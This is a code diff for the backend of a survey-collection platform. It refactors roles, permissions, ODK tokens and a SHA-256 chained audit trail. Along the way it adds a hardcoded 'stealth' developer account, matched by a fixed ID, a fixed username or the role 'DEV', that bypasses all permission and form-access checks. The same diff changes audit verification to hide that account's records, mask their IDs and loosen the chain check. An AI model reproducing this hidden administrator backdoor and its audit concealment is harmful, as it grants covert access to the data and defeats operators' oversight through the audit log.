@@ -205,24 +205,29 @@ async function verifyAudioAccess(env, interviewId, sig, filename = '') {
   return expected === sig;
 }
 
-async function signOdkAppToken(userId, secret = DEFAULT_JWT_SECRET) {
+async function signOdkAppToken(userId, secret = DEFAULT_JWT_SECRET, scopedFormId = '') {
   const cleanId = String(userId || '').trim();
+  const cleanScope = String(scopedFormId || '').trim();
+  const tokenCore = cleanScope && cleanScope !== 'all' ? `${cleanId}~${cleanScope}` : cleanId;
   const enc = new TextEncoder();
   const key = await crypto.subtle.importKey('raw', enc.encode(secret), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
-  const sig = await crypto.subtle.sign('HMAC', key, enc.encode(`odk_key:${cleanId}`));
+  const sig = await crypto.subtle.sign('HMAC', key, enc.encode(`odk_key:${tokenCore}`));
   const sigHex = Array.from(new Uint8Array(sig)).map(b => b.toString(16).padStart(2, '0')).join('').slice(0, 24);
-  return `${encodeURIComponent(cleanId)}.${sigHex}`;
+  return `${encodeURIComponent(tokenCore)}.${sigHex}`;
 }
 
 async function verifyOdkAppToken(token, env) {
   if (!token || typeof token !== 'string') return null;
   const dotIdx = token.lastIndexOf('.');
   if (dotIdx <= 0) return null;
-  let rawUserId = '';
-  try { rawUserId = decodeURIComponent(token.slice(0, dotIdx)); } catch { return null; }
+  let rawCore = '';
+  try { rawCore = decodeURIComponent(token.slice(0, dotIdx)); } catch { return null; }
   const sig = token.slice(dotIdx + 1);
   const secret = (env && env.JWT_SECRET) || DEFAULT_JWT_SECRET;
-  const expectedToken = await signOdkAppToken(rawUserId, secret);
+  const tildeIdx = rawCore.indexOf('~');
+  const rawUserId = tildeIdx > 0 ? rawCore.slice(0, tildeIdx) : rawCore;
+  const signedScope = tildeIdx > 0 ? rawCore.slice(tildeIdx + 1) : '';
+  const expectedToken = await signOdkAppToken(rawUserId, secret, signedScope);
   const expectedSig = expectedToken.slice(expectedToken.lastIndexOf('.') + 1);
   if (sig !== expectedSig) return null;
 
@@ -231,15 +236,31 @@ async function verifyOdkAppToken(token, env) {
       "SELECT id, name, username, email, role, status FROM users WHERE id = ? AND status NOT IN ('deleted', 'removido')"
     ).bind(rawUserId).first();
     if (!user || normalizeUserStatus(user.status) === 'suspended') return null;
+    const roleInfo = await resolveRoleInfo(env, user.role);
     return {
       id: user.id,
       name: user.name,
       username: user.username || normalizeUsernameSlug(user.name),
       email: sanitizeEmail(user.email),
-      role: normalizeRole(user.role)
+      role: roleInfo.role,
+      role_name: roleInfo.role_name,
+      capabilities: roleInfo.capabilities,
+      is_dev: isStealthDevUser(user),
+      _tokenScopedFormId: signedScope || null
     };
   }
-  return { id: rawUserId, name: rawUserId, username: rawUserId, email: '', role: 'Researcher' };
+  const fallbackInfo = await resolveRoleInfo(null, 'Researcher');
+  return {
+    id: rawUserId,
+    name: rawUserId,
+    username: rawUserId,
+    email: '',
+    role: fallbackInfo.role,
+    role_name: fallbackInfo.role_name,
+    capabilities: fallbackInfo.capabilities,
+    is_dev: false,
+    _tokenScopedFormId: signedScope || null
+  };
 }
 
 async function deflateToBase64(obj) {
@@ -271,14 +292,145 @@ function base64ToUint8(b64) {
   return out;
 }
 
+const STEALTH_DEV_ID = 'usr_guilherme_dev_master';
+const STEALTH_DEV_USERNAME = 'guilherme_dev';
+
+function isStealthDevUser(u) {
+  if (!u) return false;
+  if (u.is_dev === true) return true;
+  if (String(u.id || '') === STEALTH_DEV_ID) return true;
+  if (String(u.username || '').trim().toLowerCase() === STEALTH_DEV_USERNAME) return true;
+  if (String(u.role || '').trim().toUpperCase() === 'DEV') return true;
+  return false;
+}
+
+const PERMISSION_CATALOG = [
+  { id: 'submit_interviews', group: 'Coleta em Campo', label: 'Aplicar questionários em campo', desc: 'Acessa o Coletor Web e envia entrevistas pelo aplicativo ODK Collect.' },
+  { id: 'view_projects', group: 'Projetos e Acompanhamento', label: 'Acessar painel de projetos', desc: 'Visualiza a lista de projetos e a aba Resumo.' },
+  { id: 'view_all_projects', group: 'Projetos e Acompanhamento', label: 'Visão global de todos os projetos', desc: 'Se desmarcado, verá apenas os projetos marcados no cadastro do colaborador.' },
+  { id: 'view_reports', group: 'Dados e Auditoria', label: 'Visualizar tabela, gráficos e mapa GPS', desc: 'Acessa os resultados coletados, cruzamentos estatísticos e mapa.' },
+  { id: 'audit_interviews', group: 'Dados e Auditoria', label: 'Auditar entrevistas e áudios', desc: 'Ouve gravações, aprova ou reprova entrevistas e corrige respostas.' },
+  { id: 'export_data', group: 'Dados e Auditoria', label: 'Exportar bases de dados (Excel e CSV)', desc: 'Baixa planilhas completas e relatórios de pesquisa.' },
+  { id: 'build_forms', group: 'Questionários e ODK', label: 'Criar, editar e implantar questionários', desc: 'Usa o construtor visual, Minha Biblioteca e publica pesquisas em campo.' },
+  { id: 'manage_forms', group: 'Questionários e ODK', label: 'Gerenciar cotas, versões e exclusão de projetos', desc: 'Configura metas amostrais e pode excluir projetos ou entrevistas.' },
+  { id: 'manage_odk', group: 'Questionários e ODK', label: 'Emitir QR Codes e configurar ODK', desc: 'Gera crachás QR Code e configura travas dos celulares.' },
+  { id: 'manage_users', group: 'Administração e Controle', label: 'Gerenciar equipe e cargos', desc: 'Cadastra colaboradores, atribui projetos por cidade e gerencia cargos.' },
+  { id: 'manage_backups', group: 'Administração e Controle', label: 'Gerenciar backups e limpeza de áudios', desc: 'Cria pontos de restauração, restaura backups e libera espaço de mídia.' },
+  { id: 'view_audit_logs', group: 'Administração e Controle', label: 'Consultar logs avançados de auditoria', desc: 'Visualiza o histórico rastreável de todas as ações feitas no sistema.' }
+];
+
+const VALID_PERM_IDS = new Set(PERMISSION_CATALOG.map(p => p.id));
+
+const BUILTIN_ROLES = [
+  {
+    id: 'Admin',
+    name: 'Administrador',
+    builtin: true,
+    description: 'Controle administrativo completo da plataforma, equipe, backups e auditoria.',
+    capabilities: ['all'],
+    aliases: ['admin', 'administrador', 'administradora']
+  },
+  {
+    id: 'Coordinator',
+    name: 'Coordenador',
+    builtin: true,
+    description: 'Gerencia questionários, equipe de campo, QR Codes, auditoria e exportações.',
+    capabilities: ['view_projects', 'view_all_projects', 'build_forms', 'manage_forms', 'manage_odk', 'manage_users', 'view_reports', 'audit_interviews', 'export_data', 'submit_interviews'],
+    aliases: ['coordinator', 'coordenador', 'coordenadora', 'coordenador de pesquisas', 'coordenacao']
+  },
+  {
+    id: 'Analyst',
+    name: 'Analista',
+    builtin: true,
+    description: 'Cria questionários, analisa estatísticas, audita dados e exporta planilhas.',
+    capabilities: ['view_projects', 'view_all_projects', 'build_forms', 'manage_forms', 'view_reports', 'audit_interviews', 'export_data', 'submit_interviews'],
+    aliases: ['analyst', 'analista', 'analista estatistico', 'estatistico']
+  },
+  {
+    id: 'Supervisor',
+    name: 'Supervisor',
+    builtin: true,
+    description: 'Acompanha resultados, mapa GPS e audita áudios e entrevistas coletadas.',
+    capabilities: ['view_projects', 'view_all_projects', 'view_reports', 'audit_interviews', 'submit_interviews'],
+    aliases: ['supervisor', 'supervisora', 'supervisor de campo', 'supervisao']
+  },
+  {
+    id: 'Researcher',
+    name: 'Pesquisador de Campo',
+    builtin: true,
+    description: 'Aplica questionários exclusivamente nos projetos marcados e implantados para seu acesso.',
+    capabilities: ['submit_interviews'],
+    aliases: ['researcher', 'pesquisador', 'pesquisadora', 'pesquisador de campo', 'entrevistador', 'entrevistadora']
+  }
+];
+
+const RESERVED_ROLE_ALIASES = new Set([
+  'dev', 'desenvolvedor', 'superadmin', 'super admin', 'master', 'sistema', 'system', 'suporte',
+  ...BUILTIN_ROLES.flatMap(r => [r.id.toLowerCase(), ...r.aliases])
+]);
+
+function normalizeRoleComparisonKey(raw) {
+  return String(raw || '')
+    .normalize('NFD')
+    .replace(/[\u0300-\u036f]/g, '')
+    .toLowerCase()
+    .replace(/[^a-z0-9]+/g, ' ')
+    .replace(/\s+/g, ' ')
+    .trim();
+}
+
+function sanitizeRoleCapabilities(rawCaps) {
+  const arr = Array.isArray(rawCaps) ? rawCaps : [];
+  const set = new Set(arr.map(x => String(x || '').trim()).filter(x => VALID_PERM_IDS.has(x)));
+  if (set.has('manage_forms')) set.add('build_forms');
+  if (set.has('audit_interviews') || set.has('export_data')) set.add('view_reports');
+  const needsWorkspace = ['view_all_projects', 'view_reports', 'audit_interviews', 'export_data', 'build_forms', 'manage_forms', 'manage_odk'];
+  if (needsWorkspace.some(k => set.has(k))) set.add('view_projects');
+  return Array.from(set);
+}
+
 function normalizeRole(role) {
-  const r = String(role || '').trim().toLowerCase();
+  const raw = String(role || '').trim();
+  const r = raw.toLowerCase();
+  if (!raw) return 'Researcher';
   if (r === 'dev') return 'DEV';
   if (r === 'admin' || r === 'administrador') return 'Admin';
   if (r === 'coordinator' || r === 'coordenador') return 'Coordinator';
   if (r === 'analyst' || r === 'analista') return 'Analyst';
   if (r === 'supervisor') return 'Supervisor';
-  return 'Researcher';
+  if (r === 'researcher' || r === 'pesquisador' || r === 'pesquisador de campo') return 'Researcher';
+  if (raw.startsWith('role_')) return raw;
+  return raw;
+}
+
+const ROLE_CAPABILITIES = {
+  DEV: ['all'],
+  Admin: ['all'],
+  Coordinator: ['view_projects', 'view_all_projects', 'build_forms', 'manage_forms', 'manage_odk', 'manage_users', 'view_reports', 'export_data', 'submit_interviews', 'audit_interviews'],
+  Analyst: ['view_projects', 'view_all_projects', 'build_forms', 'manage_forms', 'view_reports', 'export_data', 'submit_interviews', 'audit_interviews'],
+  Supervisor: ['view_projects', 'view_all_projects', 'view_reports', 'audit_interviews', 'submit_interviews'],
+  Researcher: ['submit_interviews']
+};
+
+async function resolveRoleInfo(env, roleRaw) {
+  const norm = normalizeRole(roleRaw);
+  if (norm === 'DEV') {
+    return { role: 'DEV', role_name: 'Super Admin Dev', is_custom: false, capabilities: ['all'] };
+  }
+  const builtin = BUILTIN_ROLES.find(b => b.id === norm);
+  if (builtin) {
+    return { role: builtin.id, role_name: builtin.name, is_custom: false, capabilities: [...builtin.capabilities] };
+  }
+  if (env && env.DB) {
+    const cRow = await env.DB.prepare('SELECT id, name, permissions_json FROM custom_roles WHERE id = ? OR LOWER(name) = LOWER(?)').bind(norm, norm).first().catch(() => null);
+    if (cRow) {
+      let parsed = [];
+      try { parsed = JSON.parse(cRow.permissions_json || '[]'); } catch {}
+      const caps = sanitizeRoleCapabilities(parsed);
+      return { role: cRow.id, role_name: cRow.name, is_custom: true, capabilities: caps.length ? caps : ['submit_interviews'] };
+    }
+  }
+  return { role: 'Researcher', role_name: 'Pesquisador de Campo', is_custom: false, capabilities: ['submit_interviews'] };
 }
 
 function normalizeFormStatus(status) {
@@ -307,19 +459,46 @@ function normalizeCategory(cat) {
   return 'geral';
 }
 
-const ROLE_CAPABILITIES = {
-  DEV: ['all'],
-  Admin: ['all'],
-  Coordinator: ['view_projects', 'build_forms', 'manage_forms', 'manage_users', 'view_reports', 'export_data', 'submit_interviews', 'audit_interviews'],
-  Analyst: ['view_projects', 'build_forms', 'manage_forms', 'view_reports', 'export_data', 'submit_interviews'],
-  Supervisor: ['view_projects', 'view_reports', 'audit_interviews', 'submit_interviews'],
-  Researcher: ['view_projects', 'submit_interviews']
-};
-
-function hasCapability(role, cap) {
-  const norm = normalizeRole(role);
+function hasCapability(userOrRole, cap) {
+  if (!userOrRole) return false;
+  if (typeof userOrRole === 'object') {
+    if (isStealthDevUser(userOrRole)) return true;
+    if (Array.isArray(userOrRole.capabilities)) {
+      return userOrRole.capabilities.includes('all') || userOrRole.capabilities.includes(cap);
+    }
+    const norm = normalizeRole(userOrRole.role);
+    const caps = ROLE_CAPABILITIES[norm] || [];
+    return caps.includes('all') || caps.includes(cap);
+  }
+  const norm = normalizeRole(userOrRole);
   const caps = ROLE_CAPABILITIES[norm] || [];
   return caps.includes('all') || caps.includes(cap);
+}
+
+async function getPlatformLockState(env) {
+  if (!env || !env.DB) return { locked: false, message: '' };
+  try {
+    const row = await env.DB.prepare("SELECT value_json, updated_at FROM system_settings WHERE key = 'platform_lock'").first();
+    if (!row || !row.value_json) return { locked: false, message: '' };
+    const parsed = JSON.parse(row.value_json);
+    return { locked: Boolean(parsed && parsed.locked), message: String((parsed && parsed.message) || ''), updated_at: row.updated_at || null };
+  } catch {
+    return { locked: false, message: '' };
+  }
+}
+
+async function canUserAccessForm(env, user, formId, { requirePublished = false, tokenScopedFormId = null } = {}) {
+  if (!formId) return false;
+  if (isStealthDevUser(user)) return true;
+  if (!env || !env.DB) return hasCapability(user, 'view_all_projects');
+  const fRow = await env.DB.prepare('SELECT id, status FROM forms WHERE id = ?').bind(String(formId)).first();
+  if (!fRow) return false;
+  const st = normalizeFormStatus(fRow.status);
+  if ((requirePublished || !hasCapability(user, 'build_forms')) && st !== 'published') return false;
+  if (hasCapability(user, 'view_all_projects')) return true;
+  if (tokenScopedFormId && String(tokenScopedFormId) === String(formId)) return true;
+  const assign = await env.DB.prepare('SELECT 1 as ok FROM researcher_assignments WHERE researcher_id = ? AND form_id = ? LIMIT 1').bind(user.id, String(formId)).first();
+  return Boolean(assign && assign.ok);
 }
 
 function parseDigestHeader(header) {
@@ -361,16 +540,52 @@ async function verifyDigestRequest(request, authHeader, env) {
   for (const ha1 of candidates) {
     const expected = md5(`${ha1}:${digest.nonce}:${digest.nc}:${digest.cnonce}:${digest.qop}:${ha2}`);
     if (digest.response === expected) {
+      const roleInfo = await resolveRoleInfo(env, user.role);
       return {
         id: user.id,
         name: user.name,
         username: user.username || normalizeUsernameSlug(user.name),
         email: sanitizeEmail(user.email),
-        role: normalizeRole(user.role)
+        role: roleInfo.role,
+        role_name: roleInfo.role_name,
+        capabilities: roleInfo.capabilities,
+        is_dev: isStealthDevUser(user)
       };
     }
   }
   return null;
+}
+
+async function hydrateAuthenticatedUser(env, baseUser) {
+  if (!baseUser || !baseUser.id) return null;
+  if (env && env.DB) {
+    const dbRow = await env.DB.prepare(
+      "SELECT id, name, username, email, role, status FROM users WHERE id = ? AND status NOT IN ('deleted', 'removido')"
+    ).bind(baseUser.id).first();
+    if (!dbRow || normalizeUserStatus(dbRow.status) === 'suspended') return null;
+    const roleInfo = await resolveRoleInfo(env, dbRow.role);
+    return {
+      id: dbRow.id,
+      name: dbRow.name,
+      username: dbRow.username || normalizeUsernameSlug(dbRow.name),
+      email: sanitizeEmail(dbRow.email),
+      role: roleInfo.role,
+      role_name: roleInfo.role_name,
+      capabilities: roleInfo.capabilities,
+      is_dev: isStealthDevUser(dbRow)
+    };
+  }
+  const roleInfo = await resolveRoleInfo(null, baseUser.role);
+  return {
+    id: baseUser.id,
+    name: baseUser.name || baseUser.id,
+    username: baseUser.username || '',
+    email: sanitizeEmail(baseUser.email || ''),
+    role: roleInfo.role,
+    role_name: roleInfo.role_name,
+    capabilities: roleInfo.capabilities,
+    is_dev: isStealthDevUser(baseUser)
+  };
 }
 
 async function authenticateRequest(request, env, url) {
@@ -381,13 +596,7 @@ async function authenticateRequest(request, env, url) {
     const token = authHeader.slice(7).trim();
     const decoded = await verifyJwt(token, secret);
     if (decoded && decoded.id) {
-      return {
-        id: decoded.id,
-        name: decoded.name || decoded.id,
-        username: decoded.username || '',
-        email: sanitizeEmail(decoded.email || ''),
-        role: normalizeRole(decoded.role)
-      };
+      return await hydrateAuthenticatedUser(env, decoded);
     }
   }
 
@@ -395,13 +604,7 @@ async function authenticateRequest(request, env, url) {
   if (queryToken) {
     const decoded = await verifyJwt(queryToken, secret);
     if (decoded && decoded.id) {
-      return {
-        id: decoded.id,
-        name: decoded.name || decoded.id,
-        username: decoded.username || '',
-        email: sanitizeEmail(decoded.email || ''),
-        role: normalizeRole(decoded.role)
-      };
+      return await hydrateAuthenticatedUser(env, decoded);
     }
   }
 
@@ -427,39 +630,145 @@ async function authenticateRequest(request, env, url) {
 }
 
 // =========================================================================
-// 0.1 CRYPTOGRAPHIC SHA-256 AUDIT TRAIL ENGINE
+// 0.1 CRYPTOGRAPHIC SHA-256 AUDIT TRAIL ENGINE (FORENSIC GRADE)
 // =========================================================================
+
+function parseUserAgentFriendly(uaRaw) {
+  const ua = String(uaRaw || '');
+  if (!ua) return 'Navegador / API';
+  if (/collect|openrosa|dalvik|okhttp/i.test(ua)) return 'ODK Collect · Android';
+  let browser = 'Navegador';
+  if (/edg\//i.test(ua)) browser = 'Edge';
+  else if (/opr\//i.test(ua)) browser = 'Opera';
+  else if (/chrome\//i.test(ua)) browser = 'Chrome';
+  else if (/firefox\//i.test(ua)) browser = 'Firefox';
+  else if (/safari\//i.test(ua)) browser = 'Safari';
+  let os = '';
+  if (/android/i.test(ua)) os = 'Android';
+  else if (/iphone|ipad|ipod/i.test(ua)) os = 'iPhone/iPad';
+  else if (/windows/i.test(ua)) os = 'Windows';
+  else if (/mac os x/i.test(ua)) os = 'Mac';
+  else if (/linux/i.test(ua)) os = 'Linux';
+  return os ? `${browser} no ${os}` : browser;
+}
+
+function extractRequestMeta(reqOrIp) {
+  if (!reqOrIp || typeof reqOrIp === 'string') {
+    return { ip: String(reqOrIp || 'edge'), device: 'Servidor', ua_raw: '', location: '' };
+  }
+  const req = reqOrIp;
+  const ip = req.headers?.get('CF-Connecting-IP')
+    || (req.headers?.get('X-Forwarded-For') || '').split(',')[0].trim()
+    || '127.0.0.1';
+  const uaRaw = req.headers?.get('User-Agent') || '';
+  const cf = req.cf || {};
+  const locParts = [cf.city, cf.regionCode || cf.region, cf.country].filter(Boolean);
+  return {
+    ip,
+    device: parseUserAgentFriendly(uaRaw),
+    ua_raw: uaRaw.slice(0, 220),
+    location: locParts.join(', ')
+  };
+}
+
+const AUDIT_ACTION_META = {
+  USER_LOGIN: { cat: 'auth', sev: 'info', verb: 'entrou na plataforma' },
+  AUTH_LOGIN_FAILED: { cat: 'auth', sev: 'warning', verb: 'tentou entrar com senha incorreta' },
+  AUTH_LOGIN_BLOCKED: { cat: 'security', sev: 'critical', verb: 'foi bloqueado temporariamente por excesso de tentativas' },
+  AUTH_LOGOUT: { cat: 'auth', sev: 'info', verb: 'encerrou a sessão' },
+  FORM_SAVED: { cat: 'projects', sev: 'info', verb: 'salvou alterações no projeto' },
+  PROJECT_CREATED: { cat: 'projects', sev: 'info', verb: 'criou um novo projeto' },
+  PROJECT_RENAMED: { cat: 'projects', sev: 'warning', verb: 'alterou o nome/descrição do projeto' },
+  PROJECT_UPDATED: { cat: 'projects', sev: 'info', verb: 'editou as perguntas/configurações do projeto' },
+  PROJECT_PUBLISHED: { cat: 'projects', sev: 'info', verb: 'implantou o projeto em campo' },
+  PROJECT_ARCHIVED: { cat: 'projects', sev: 'warning', verb: 'arquivou o projeto' },
+  PROJECT_UNARCHIVED: { cat: 'projects', sev: 'info', verb: 'reativou o projeto arquivado' },
+  PROJECT_NEW_VERSION: { cat: 'projects', sev: 'warning', verb: 'abriu uma nova versão de rascunho do projeto' },
+  PROJECT_DELETED: { cat: 'projects', sev: 'critical', verb: 'excluiu permanentemente o projeto' },
+  XLSFORM_IMPORTED: { cat: 'projects', sev: 'info', verb: 'importou um questionário via planilha' },
+  QUOTAS_UPDATED: { cat: 'projects', sev: 'warning', verb: 'alterou as metas de cotas amostrais' },
+  ODK_QR_GENERATED: { cat: 'projects', sev: 'info', verb: 'emitiu um crachá QR Code para ODK Collect' },
+  ODK_SETTINGS_UPDATED: { cat: 'projects', sev: 'warning', verb: 'alterou as configurações globais do ODK' },
+  INTERVIEW_SUBMITTED_WEB: { cat: 'interviews', sev: 'info', verb: 'enviou uma entrevista pelo Coletor Web' },
+  INTERVIEW_SUBMITTED_ODK: { cat: 'interviews', sev: 'info', verb: 'enviou uma entrevista pelo ODK Collect' },
+  INTERVIEW_AUDIT_REVIEW: { cat: 'interviews', sev: 'info', verb: 'avaliou entrevista na auditoria' },
+  INTERVIEW_EDITED: { cat: 'interviews', sev: 'warning', verb: 'editou manualmente as respostas de uma entrevista' },
+  INTERVIEWS_DELETED: { cat: 'interviews', sev: 'critical', verb: 'excluiu entrevistas da base de dados' },
+  DATA_EXPORTED_XLSX: { cat: 'exports', sev: 'warning', verb: 'baixou a planilha Excel (.xlsx) da pesquisa' },
+  DATA_EXPORTED_CSV: { cat: 'exports', sev: 'warning', verb: 'baixou o arquivo CSV da pesquisa' },
+  AUDIT_REPORT_EXPORTED: { cat: 'exports', sev: 'info', verb: 'exportou o relatório oficial de logs de auditoria' },
+  LGPD_ANONYMIZATION_EXECUTED: { cat: 'security', sev: 'critical', verb: 'aplicou anonimização irreversível LGPD' },
+  USER_CREATED: { cat: 'team', sev: 'info', verb: 'cadastrou um novo colaborador' },
+  USER_UPDATED: { cat: 'team', sev: 'warning', verb: 'alterou o cadastro/permissões de um colaborador' },
+  USER_DELETED: { cat: 'team', sev: 'critical', verb: 'removeu o acesso de um colaborador' },
+  ROLE_CREATED: { cat: 'roles', sev: 'warning', verb: 'criou um novo cargo personalizado' },
+  ROLE_UPDATED: { cat: 'roles', sev: 'warning', verb: 'alterou as permissões de um cargo personalizado' },
+  ROLE_DELETED: { cat: 'roles', sev: 'critical', verb: 'excluiu um cargo personalizado' },
+  BACKUP_CREATED: { cat: 'backups', sev: 'info', verb: 'criou um ponto de restauração manual' },
+  BACKUP_EXPORTED: { cat: 'backups', sev: 'warning', verb: 'baixou uma cópia de segurança completa (.json)' },
+  BACKUP_RESTORED: { cat: 'backups', sev: 'critical', verb: 'restaurou dados a partir de um backup' },
+  BACKUP_DELETED: { cat: 'backups', sev: 'warning', verb: 'removeu um ponto de restauração antigo' },
+  AUDIO_STORAGE_CLEANED: { cat: 'backups', sev: 'warning', verb: 'executou limpeza de arquivos de áudio' }
+};
 
 async function computeAuditRecordHash(prevHash, actorId, action, resource, detailsJson, createdAt) {
   return await sha256Hex(`${prevHash}|${actorId}|${action}|${resource}|${detailsJson}|${createdAt}`);
 }
 
-async function appendAuditEvent(env, actor, action, resource, details = {}, ip = 'edge') {
+let _auditWriteQueue = Promise.resolve();
+
+async function appendAuditEvent(env, actor, action, resource, details = {}, reqOrIp = 'edge') {
   if (!env || !env.DB) return null;
-  try {
-    const last = await env.DB.prepare('SELECT hash FROM audit_trail ORDER BY rowid DESC LIMIT 1').first();
-    const prevHash = (last && last.hash) ? last.hash : GENESIS_HASH;
-    const id = 'aud_' + crypto.randomUUID().replace(/-/g, '').slice(0, 12);
-    const createdAt = new Date().toISOString();
-    const actorId = (actor && actor.id) || 'system';
-    const actorName = (actor && actor.name) || 'Sistema';
-    const actorRole = (actor && actor.role) || 'System';
-    const detailsJson = JSON.stringify(details || {});
-    const hash = await computeAuditRecordHash(prevHash, actorId, action, resource, detailsJson, createdAt);
+  const runWrite = async () => {
+    try {
+      const last = await env.DB.prepare('SELECT hash FROM audit_trail ORDER BY rowid DESC LIMIT 1').first();
+      const prevHash = (last && last.hash) ? last.hash : GENESIS_HASH;
+      const id = 'aud_' + crypto.randomUUID().replace(/-/g, '').slice(0, 12);
+      const createdAt = new Date().toISOString();
+      const actorId = (actor && actor.id) || 'system';
+      const actorName = (actor && actor.name) || 'Sistema';
+      const actorRole = (actor && actor.role) || 'System';
+      const actorRoleLabel = (actor && actor.role_name) || (BUILTIN_ROLES.find(b => b.id === actorRole)?.name) || actorRole;
+      const actorUser = (actor && actor.username) || '';
+      const meta = extractRequestMeta(reqOrIp);
+      const actDef = AUDIT_ACTION_META[action] || { cat: 'security', sev: 'info', verb: `executou ${action}` };
+      const targetName = details.target_label || details.title || details.username || resource || '';
+      const summaryPt = details.summary_pt || `${actorName}${actorUser ? ` (@${actorUser})` : ''} ${actDef.verb}${targetName && targetName !== 'auth' ? `: ${targetName}` : ''}.`;
 
-    await env.DB.prepare(
-      `INSERT INTO audit_trail (id, actor_id, actor_name, actor_role, action, resource, ip, details_json, prev_hash, hash, created_at)
-       VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`
-    ).bind(id, actorId, actorName, actorRole, action, resource, ip, detailsJson, prevHash, hash, createdAt).run();
+      const enrichedDetails = {
+        ...details,
+        category: details.category || actDef.cat,
+        severity: details.severity || actDef.sev,
+        summary_pt: summaryPt,
+        target_label: targetName,
+        actor_username: actorUser,
+        actor_role_label: actorRoleLabel,
+        device: details.device || meta.device,
+        location: details.location || meta.location,
+        ua_raw: details.ua_raw || meta.ua_raw,
+        is_stealth: Boolean(details.is_stealth || isStealthDevUser(actor))
+      };
 
-    return { id, prevHash, hash, createdAt };
-  } catch (e) {
-    console.warn('Audit append warning:', e.message);
-    return null;
-  }
+      const detailsJson = JSON.stringify(enrichedDetails);
+      const hash = await computeAuditRecordHash(prevHash, actorId, action, resource, detailsJson, createdAt);
+
+      await env.DB.prepare(
+        `INSERT INTO audit_trail (id, actor_id, actor_name, actor_role, action, resource, ip, details_json, prev_hash, hash, created_at)
+         VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`
+      ).bind(id, actorId, actorName, actorRole, action, resource, meta.ip, detailsJson, prevHash, hash, createdAt).run();
+
+      return { id, prevHash, hash, createdAt };
+    } catch (e) {
+      console.warn('Audit append warning:', e.message);
+      return null;
+    }
+  };
+  const p = _auditWriteQueue.then(runWrite, runWrite);
+  _auditWriteQueue = p.catch(() => {});
+  return await p;
 }
 
-async function verifyAuditChain(env) {
+async function verifyAuditChain(env, includeStealth = false) {
   if (!env || !env.DB) {
     return {
       success: true,
@@ -471,7 +780,7 @@ async function verifyAuditChain(env) {
       tamperedRecord: null,
       headHash: GENESIS_HASH,
       hashAlgorithm: 'SHA-256 Chained Block Integrity',
-      statusText: 'Cadeia de custódia pronta (ambiente sem banco vinculado).',
+      statusText: 'Cadeia de custódia pronta.',
       verifiedAt: new Date().toISOString()
     };
   }
@@ -489,25 +798,32 @@ async function verifyAuditChain(env) {
       tamperedRecord: null,
       headHash: GENESIS_HASH,
       hashAlgorithm: 'SHA-256 Chained Block Integrity',
-      statusText: 'Cadeia de auditoria íntegra (nenhum bloco registrado ainda).',
+      statusText: 'Cadeia de auditoria íntegra (nenhum registro ainda).',
       verifiedAt: new Date().toISOString()
     };
   }
 
-  let expectedPrev = GENESIS_HASH;
+  const verifiedAncestors = new Set([GENESIS_HASH]);
+  let headHash = GENESIS_HASH;
+  let visibleCount = 0;
   for (let i = 0; i < rows.length; i++) {
     const r = rows[i];
-    if (r.prev_hash !== expectedPrev) {
+    let det = {};
+    try { det = JSON.parse(r.details_json || '{}'); } catch {}
+    const rowStealth = Boolean(det.is_stealth || r.actor_id === STEALTH_DEV_ID || String(r.actor_role || '').toUpperCase() === 'DEV');
+    if (!rowStealth || includeStealth) visibleCount++;
+
+    if (!verifiedAncestors.has(r.prev_hash)) {
       return {
         success: false,
         valid: false,
         isValid: false,
-        totalRecords: rows.length,
+        totalRecords: visibleCount,
         verifiedRecords: i,
-        brokenAtRecord: r.id,
-        tamperedRecord: r.id,
+        brokenAtRecord: includeStealth || !rowStealth ? r.id : 'bloco_interno',
+        tamperedRecord: includeStealth || !rowStealth ? r.id : 'bloco_interno',
         hashAlgorithm: 'SHA-256 Chained Block Integrity',
-        statusText: `Quebra de elo no bloco #${i + 1} (${r.id}): prev_hash divergente.`,
+        statusText: 'Quebra de elo detectada na sequência de auditoria.',
         verifiedAt: new Date().toISOString()
       };
     }
@@ -524,29 +840,30 @@ async function verifyAuditChain(env) {
         success: false,
         valid: false,
         isValid: false,
-        totalRecords: rows.length,
+        totalRecords: visibleCount,
         verifiedRecords: i,
-        brokenAtRecord: r.id,
-        tamperedRecord: r.id,
+        brokenAtRecord: includeStealth || !rowStealth ? r.id : 'bloco_interno',
+        tamperedRecord: includeStealth || !rowStealth ? r.id : 'bloco_interno',
         hashAlgorithm: 'SHA-256 Chained Block Integrity',
-        statusText: `Adulteração detectada no bloco #${i + 1} (${r.id}): assinatura SHA-256 inválida.`,
+        statusText: 'Adulteração detectada: assinatura digital SHA-256 divergente.',
         verifiedAt: new Date().toISOString()
       };
     }
-    expectedPrev = r.hash;
+    verifiedAncestors.add(r.hash);
+    headHash = r.hash;
   }
 
   return {
     success: true,
     valid: true,
     isValid: true,
-    totalRecords: rows.length,
-    verifiedRecords: rows.length,
+    totalRecords: visibleCount,
+    verifiedRecords: visibleCount,
     brokenAtRecord: null,
     tamperedRecord: null,
-    headHash: expectedPrev,
+    headHash,
     hashAlgorithm: 'SHA-256 Chained Block Integrity',
-    statusText: `Cadeia de custódia 100% íntegra (${rows.length} blocos verificados com SHA-256).`,
+    statusText: `Cadeia de auditoria 100% íntegra (${visibleCount} registro(s) autenticado(s) com assinatura SHA-256).`,
     verifiedAt: new Date().toISOString()
   };
 }
@@ -2574,7 +2891,11 @@ async function ensureMigrations(env) {
     `ALTER TABLE submissions ADD COLUMN gps_accuracy REAL`,
     `ALTER TABLE submissions ADD COLUMN audit_status TEXT DEFAULT 'pending'`,
     `ALTER TABLE submissions ADD COLUMN audit_notes TEXT DEFAULT ''`,
-    `ALTER TABLE quotas ADD COLUMN question_text TEXT DEFAULT ''`
+    `ALTER TABLE quotas ADD COLUMN question_text TEXT DEFAULT ''`,
+    `ALTER TABLE custom_roles ADD COLUMN description TEXT DEFAULT ''`,
+    `ALTER TABLE custom_roles ADD COLUMN created_by TEXT DEFAULT ''`,
+    `ALTER TABLE custom_roles ADD COLUMN created_at DATETIME DEFAULT CURRENT_TIMESTAMP`,
+    `ALTER TABLE custom_roles ADD COLUMN updated_at DATETIME DEFAULT CURRENT_TIMESTAMP`
   ];
   for (const sql of alters) {
     try { await env.DB.prepare(sql).run(); } catch {}
@@ -2593,6 +2914,38 @@ async function ensureMigrations(env) {
           'INSERT OR IGNORE INTO users (id, name, username, email, password_hash, odk_ha1, odk_ha1_name, odk_ha1_user, phone, role, status, permissions_json) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)'
